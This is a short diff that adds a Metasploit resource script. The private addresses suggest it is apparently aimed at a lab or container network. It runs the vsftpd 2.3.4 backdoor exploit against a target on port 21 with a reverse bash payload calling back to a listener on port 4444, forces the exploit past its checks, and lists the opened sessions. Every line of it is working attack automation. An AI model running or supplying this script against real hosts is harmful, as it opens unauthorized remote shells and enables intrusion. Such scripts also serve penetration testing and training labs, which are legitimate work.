@@ -1,0 +1,13 @@
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 172.28.0.10
+set RPORT 21
+set PAYLOAD cmd/unix/reverse_bash
+set LHOST 172.28.0.1
+set LPORT 4444
+set AutoCheck false
+set ForceExploit true
+set ExitOnSession false
+exploit -j
+sleep 20
+sessions -l
+exit
